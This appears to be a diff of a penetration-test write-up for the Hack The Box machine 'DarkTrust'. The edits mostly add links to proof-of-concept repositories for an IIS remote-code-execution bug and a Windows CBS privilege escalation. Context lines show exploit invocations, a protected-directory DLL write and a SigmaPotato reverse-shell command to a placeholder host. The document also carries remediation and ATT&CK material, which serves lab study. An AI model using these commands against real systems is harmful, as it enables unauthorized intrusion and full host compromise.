@@ -17,9 +17,9 @@ cover_image: "https://raw.githubusercontent.com/araizcorp/araizcorp-writeups/mai
 
 **Technical Security Assessment & Penetration Testing Report** conducted on the target environment **DarkTrust** hosted on **Hack The Box**, executed in accordance with **PTES (Penetration Testing Execution Standard)** and **NIST SP 800-115** methodologies.
 
-> **Associated Exploit Research Repositories:**
-> - **Initial Access PoC (`CVE-2026-142748`):** [araizcorp/CVE-2026-142748-ORPHEUS-IIS](https://github.com/araizcorp/CVE-2026-142748-ORPHEUS-IIS)
-> - **Local Privilege Primitive (`CVE-2026-88235`):** [araizcorp/CVE-2026-88235-DAEDALUS-CBS](https://github.com/araizcorp/CVE-2026-88235-DAEDALUS-CBS)
+> **Associated Exploit Research Repositories & Technical Deep Dives:**
+> - **Initial Access PoC (`CVE-2026-142748`):** [GitHub: araizcorp/CVE-2026-142748-ORPHEUS-IIS](https://github.com/araizcorp/CVE-2026-142748-ORPHEUS-IIS) · [Dev.to Technical Article](https://dev.to/araizcorp/cve-2026-142748-nemesiis-unauthenticated-classic-aspnet-rce-on-iis-orpheus-iis-l3d)
+> - **Local Privilege Primitive (`CVE-2026-88235`):** [GitHub: araizcorp/CVE-2026-88235-DAEDALUS-CBS](https://github.com/araizcorp/CVE-2026-88235-DAEDALUS-CBS) · [Dev.to Technical Article](https://dev.to/araizcorp/cve-2026-88235-trustfall-windows-cbs-trustedinstaller-primitive-daedalus-cbs-417e)
 
 ---
 
@@ -27,9 +27,9 @@ cover_image: "https://raw.githubusercontent.com/araizcorp/araizcorp-writeups/mai
 
 * **Assessment Objective:** Identify, validate, and remediate chained security vulnerabilities across the Windows Server target host to assess business impact on confidentiality, integrity, and availability.
 * **Risk Rating:** `CRITICAL` (Unauthenticated remote code execution on IIS/ASP.NET chained with local credential recovery, an `INTERACTIVE` CBS TrustFall primitive, and `SYSTEM` token impersonation).
-* **Initial Access Vector:** Unauthenticated classic ASP.NET / IIS code-generation vulnerability (`CVE-2026-142748` — NemesIIS) validated with `ORPHEUS-IIS`.
+* **Initial Access Vector:** Unauthenticated classic ASP.NET / IIS code-generation vulnerability ([CVE-2026-142748 — NemesIIS](https://github.com/araizcorp/CVE-2026-142748-ORPHEUS-IIS)) validated with [`ORPHEUS-IIS`](https://github.com/araizcorp/CVE-2026-142748-ORPHEUS-IIS).
 * **Lateral Pivot Vector:** Recoverable session credentials stored in `WinSCP.ini`, enabling RDP logon and acquisition of an `INTERACTIVE` token.
-* **Privilege Escalation Vector:** Windows CBS External Transformer Executor (`CVE-2026-88235` — TrustFall) via `DAEDALUS-CBS` staging a protected WBEM DLL, followed by `SeImpersonatePrivilege` escalation via SigmaPotato.
+* **Privilege Escalation Vector:** Windows CBS External Transformer Executor ([CVE-2026-88235 — TrustFall](https://github.com/araizcorp/CVE-2026-88235-DAEDALUS-CBS)) via [`DAEDALUS-CBS`](https://github.com/araizcorp/CVE-2026-88235-DAEDALUS-CBS) staging a protected WBEM DLL, followed by `SeImpersonatePrivilege` escalation via SigmaPotato.
 * **Engagement Outcome:** Complete Host Compromise (`User` and `SYSTEM` access verified; credentials and flag values sanitized).
 
 ### Target Technical Specifications
@@ -40,7 +40,7 @@ cover_image: "https://raw.githubusercontent.com/araizcorp/araizcorp-writeups/mai
 | **Platform** | Hack The Box |
 | **Operating System** | Microsoft Windows Server (IIS 10.0 / .NET Framework 4.8.1) |
 | **Difficulty Rating** | Medium |
-| **Associated CVE(s)** | `CVE-2026-142748` (NemesIIS), `CVE-2026-88235` (TrustFall) |
+| **Associated CVE(s)** | [`CVE-2026-142748` (ORPHEUS-IIS)](https://github.com/araizcorp/CVE-2026-142748-ORPHEUS-IIS), [`CVE-2026-88235` (DAEDALUS-CBS)](https://github.com/araizcorp/CVE-2026-88235-DAEDALUS-CBS) |
 | **Initial Foothold Vector** | Unauthenticated ASP.NET WinSxS carrier compilation (`DARKTRUST\svc_web`) |
 | **Privilege Escalation Vector** | `INTERACTIVE` RDP token → `ICbsSession9` / `TiWorker.exe` protected write → `NETWORK SERVICE` → `SYSTEM` |
 | **Lead Penetration Tester** | Pedro Araiz (`araizcorp`) |
@@ -107,8 +107,8 @@ whatweb https://<TARGET_IP>
 
 ---
 
-#### Step 03: WinSxS Carrier Discovery (`CVE-2026-142748`)
-Running `orpheus_iis.py` to probe installed WinSxS ASP.NET components with compact marker payloads below the ~254-character URL segment limit.
+#### Step 03: WinSxS Carrier Discovery ([CVE-2026-142748](https://github.com/araizcorp/CVE-2026-142748-ORPHEUS-IIS))
+Running [`orpheus_iis.py`](https://github.com/araizcorp/CVE-2026-142748-ORPHEUS-IIS/blob/main/orpheus_iis.py) to probe installed WinSxS ASP.NET components with compact marker payloads below the ~254-character URL segment limit.
 
 ```bash
 ./orpheus_iis.py -url https://<TARGET_IP> --insecure
@@ -120,8 +120,8 @@ Running `orpheus_iis.py` to probe installed WinSxS ASP.NET components with compa
 
 ---
 
-#### Step 04: Remote Command Execution via ORPHEUS-IIS
-Validating unauthenticated remote command execution using the `X-C` header asynchronous execution stage.
+#### Step 04: Remote Command Execution via [ORPHEUS-IIS](https://github.com/araizcorp/CVE-2026-142748-ORPHEUS-IIS)
+Validating unauthenticated remote command execution using the `X-C` header asynchronous execution stage ([CVE-2026-142748 PoC](https://github.com/araizcorp/CVE-2026-142748-ORPHEUS-IIS)).
 
 ```bash
 ./orpheus_iis.py -url https://<TARGET_IP> --insecure --cmd "whoami"
@@ -174,8 +174,8 @@ xfreerdp /v:<TARGET_IP> /u:<RECOVERED_USER> /p:'<REDACTED>' /dynamic-resolution
 
 ---
 
-#### Step 08: Non-Destructive TrustFall Check (`CVE-2026-88235`)
-Transferring `daedalus_cbs.exe` to the RDP session and running the non-destructive `check` mode to verify `ICbsSession9` and `CreateExternalTransformerExecutor` access.
+#### Step 08: Non-Destructive TrustFall Check ([CVE-2026-88235](https://github.com/araizcorp/CVE-2026-88235-DAEDALUS-CBS))
+Transferring [`daedalus_cbs.exe`](https://github.com/araizcorp/CVE-2026-88235-DAEDALUS-CBS/tree/main/build) to the RDP session and running the non-destructive `check` mode to verify `ICbsSession9` and `CreateExternalTransformerExecutor` access ([DAEDALUS-CBS](https://github.com/araizcorp/CVE-2026-88235-DAEDALUS-CBS)).
 
 ```powershell
 .\daedalus_cbs.exe check
@@ -187,8 +187,8 @@ Transferring `daedalus_cbs.exe` to the RDP session and running the non-destructi
 
 ---
 
-#### Step 09: Protected WBEM Staging via TiWorker (`CopyData`)
-Using `daedalus_cbs.exe copy` to construct an offline servicing `CopyData` manifest executed by `TiWorker.exe` (`TrustedInstaller`), placing a controlled DLL into the protected `C:\Windows\System32\wbem\` directory.
+#### Step 09: Protected WBEM Staging via TiWorker (`CopyData` — [CVE-2026-88235](https://github.com/araizcorp/CVE-2026-88235-DAEDALUS-CBS))
+Using [`daedalus_cbs.exe copy`](https://github.com/araizcorp/CVE-2026-88235-DAEDALUS-CBS) to construct an offline servicing `CopyData` manifest executed by `TiWorker.exe` (`TrustedInstaller`), placing a controlled DLL into the protected `C:\Windows\System32\wbem\` directory.
 
 ```powershell
 .\daedalus_cbs.exe copy `
@@ -234,8 +234,8 @@ C:\Users\Public\SigmaPotato.exe --revshell <VPN_IP> <PORT>
 
 | Finding & Precondition | Attack Path Impact | Remediation Action | Repeatable Verification Command |
 | :--- | :--- | :--- | :--- |
-| **P1: Classic ASP.NET Code-Generation RCE (`CVE-2026-142748`)**<br>*Precondition:* Unpatched IIS 10 / ASP.NET 4.x exposing WinSxS endpoints and vulnerable URL path reduction. | **Critical (Initial Foothold)**<br>Allowed unauthenticated remote command execution as `DARKTRUST\svc_web`. | Apply Microsoft security updates, restrict legacy WebAdmin WinSxS paths, and block anomalous `U+2028` / cookieless paths at WAF/IIS. | `powershell -Command "Get-HotFix \| Sort-Object InstalledOn -Descending \| Select-Object -First 5"` |
-| **P1: Windows CBS External Transformer Privilege Escalation (`CVE-2026-88235`)**<br>*Precondition:* Any `INTERACTIVE` caller permitted to activate `ICbsSession9` and commit `CopyData` transforms via `TiWorker.exe`. | **Critical (Protected System Write)**<br>Allowed unprivileged RDP users to write binaries into `C:\Windows\System32\wbem\`. | Apply Microsoft TrustFall / CBS security patches and alert on non-admin `TiWorker.exe` writes to protected directories. | `.\daedalus_cbs.exe check` (Expected: `[NOT CONFIRMED]` / `E_ACCESSDENIED`) |
+| **P1: Classic ASP.NET Code-Generation RCE ([`CVE-2026-142748`](https://github.com/araizcorp/CVE-2026-142748-ORPHEUS-IIS))**<br>*Precondition:* Unpatched IIS 10 / ASP.NET 4.x exposing WinSxS endpoints and vulnerable URL path reduction. | **Critical (Initial Foothold)**<br>Allowed unauthenticated remote command execution as `DARKTRUST\svc_web`. | Apply Microsoft security updates, restrict legacy WebAdmin WinSxS paths, and block anomalous `U+2028` / cookieless paths at WAF/IIS. | `powershell -Command "Get-HotFix \| Sort-Object InstalledOn -Descending \| Select-Object -First 5"` |
+| **P1: Windows CBS External Transformer Privilege Escalation ([`CVE-2026-88235`](https://github.com/araizcorp/CVE-2026-88235-DAEDALUS-CBS))**<br>*Precondition:* Any `INTERACTIVE` caller permitted to activate `ICbsSession9` and commit `CopyData` transforms via `TiWorker.exe`. | **Critical (Protected System Write)**<br>Allowed unprivileged RDP users to write binaries into `C:\Windows\System32\wbem\`. | Apply Microsoft TrustFall / CBS security patches and alert on non-admin `TiWorker.exe` writes to protected directories. | `.\daedalus_cbs.exe check` (Expected: `[NOT CONFIRMED]` / `E_ACCESSDENIED`) |
 | **P2: Recoverable WinSCP Stored Credentials**<br>*Precondition:* Plaintext-recoverable session passwords stored in `C:\Program Files\WinSCP\WinSCP.ini`. | **High (Lateral Pivot)**<br>Bridged non-interactive `svc_web` service logon to an `INTERACTIVE` RDP session. | Remove static `WinSCP.ini` credentials, mandate WinSCP master password or key-based auth, and restrict RDP logon rights. | `Select-String -Path 'C:\Program Files\WinSCP\WinSCP.ini' -Pattern 'Password='` |
 
 #### 🔬 Repeatable Verification Procedures (Defensive Validation)
@@ -279,11 +279,11 @@ CreateExternalTransformerExecutor failed (Access Denied / non-zero HRESULT).
 | Tactic | Technique ID | Technique Name | Technical Application in Engagement |
 | :--- | :--- | :--- | :--- |
 | **Reconnaissance** | `T1595.002` | Active Scanning: Vulnerability Scanning | Full TCP port scan and IIS/ASP.NET stack fingerprinting |
-| **Initial Access** | `T1190` | Exploit Public-Facing Application | Unauthenticated RCE via `CVE-2026-142748` (`ORPHEUS-IIS`) |
+| **Initial Access** | `T1190` | Exploit Public-Facing Application | Unauthenticated RCE via [`CVE-2026-142748`](https://github.com/araizcorp/CVE-2026-142748-ORPHEUS-IIS) (`ORPHEUS-IIS`) |
 | **Execution** | `T1059.001` | Command and Scripting Interpreter: PowerShell | In-memory PowerShell reverse callback as `DARKTRUST\svc_web` |
 | **Credential Access** | `T1552.001` | Unsecured Credentials: Credentials in Files | Extraction of stored session credentials from `WinSCP.ini` |
 | **Lateral Movement** | `T1021.001` | Remote Services: Remote Desktop Protocol | RDP login establishing an `INTERACTIVE` desktop context |
-| **Privilege Escalation** | `T1068` | Exploitation for Privilege Escalation | `CVE-2026-88235` (`DAEDALUS-CBS`) writing WBEM DLL via `TiWorker.exe` |
+| **Privilege Escalation** | `T1068` | Exploitation for Privilege Escalation | [`CVE-2026-88235`](https://github.com/araizcorp/CVE-2026-88235-DAEDALUS-CBS) (`DAEDALUS-CBS`) writing WBEM DLL via `TiWorker.exe` |
 | **Privilege Escalation** | `T1134.001` | Access Token Manipulation: Token Impersonation | `SeImpersonatePrivilege` abuse via SigmaPotato to obtain `SYSTEM` |
 
 ---
